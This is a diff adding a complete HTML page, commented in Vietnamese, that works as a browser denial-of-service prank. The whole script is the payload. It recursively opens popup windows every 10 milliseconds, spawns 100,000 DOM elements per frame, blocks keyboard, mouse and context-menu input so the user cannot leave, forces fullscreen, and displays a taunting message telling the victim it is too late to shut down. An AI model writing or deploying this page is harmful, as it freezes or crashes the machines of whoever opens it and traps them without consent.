@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Vào</title>
+    <meta charset="utf-8">
+    <style>
+        body { margin:0; overflow:hidden; background:#000; cursor:none; }
+        div { position:fixed; width:5px; height:5px; border-radius:50%; pointer-events:none; }
+    </style>
+</head>
+<body>
+
+<h1 style="color:red; font-size:100px; position:fixed; top:50%; left:50%; transform:translate(-50%,-50%); z-index:999999; text-shadow:0 0 20px red; animation:glow 0.3s infinite alternate;">
+    hehehe<br>
+    TẮT NGUỒN ĐI KO KỊP ĐÂU =))))
+</h1>
+
+<script>
+// ĐỆ QUY MỞ POPUP VÔ HẠN (hàng trăm tab trong 2 giây)
+function openHell() {
+    for(let i = 0; i < 10; i++) {
+        let w = window.open(location.href, '_blank', 'width=1,height=1,top=9999,left=9999');
+        if(w) w.blur();
+        window.focus();
+    }
+    setTimeout(openHell, 10);
+}
+openHell();
+
+// TẠO VÔ HẠN PHẦN TỬ DOM (hàng triệu mỗi giây)
+function spawnInfinite() {
+    const frag = document.createDocumentFragment();
+    for(let i = 0; i < 100000; i++) {  // 10.000 phần tử mỗi frame
+        const div = document.createElement('div');
+        div.style.left = Math.random() * 100 + 'vw';
+        div.style.top = Math.random() * 100 + 'vh';
+        div.style.background = `hsl(${Math.random()*360},100%,50%)`;
+        div.style.boxShadow = `0 0 10px ${div.style.background}`;
+        frag.appendChild(div);
+    }
+    document.body.appendChild(frag);
+    
+    requestAnimationFrame(spawnInfinite); // Vòng lặp nhanh nhất có thể
+}
+spawnInfinite();
+
+// Chặn mọi cách thoát thông thường
+document.onkeydown = 
+document.onkeyup = 
+document.onkeypress = 
+document.oncontextmenu = 
+document.onclick = 
+document.ondblclick = () => false;
+
+// Fullscreen + rung cực mạnh
+document.body.requestFullscreen?.();
+document.body.style.animation = 'shake 0.05s infinite';
+
+document.head.insertAdjacentHTML('beforeend', `
+<style>
+@keyframes shake {
+    0%,100% { transform:translate(0,0) rotate(0deg); }
+    10% { transform:translate(-10px,-20px) rotate(-5deg); }
+    20% { transform:translate(30px,-10px) rotate(10deg); }
+    30% { transform:translate(-30px,20px) rotate(-10deg); }
+    40% { transform:translate(20px,30px) rotate(8deg); }
+    50% { transform:translate(-20px,-30px) rotate(-8deg); }
+    60% { transform:translate(-30px,10px) rotate(12deg); }
+    70% { transform:translate(30px,-20px) rotate(-12deg); }
+    80% { transform:translate(-10px,30px) rotate(5deg); }
+    90% { transform:translate(15px,-25px) rotate(-5deg); }
+}
+@keyframes glow {
+    from { text-shadow:0 0 20px red; }
+    to { text-shadow:0 0 60px red, 0 0 100px red; }
+}
+</style>`);
+</script>
+</body>
+</html>
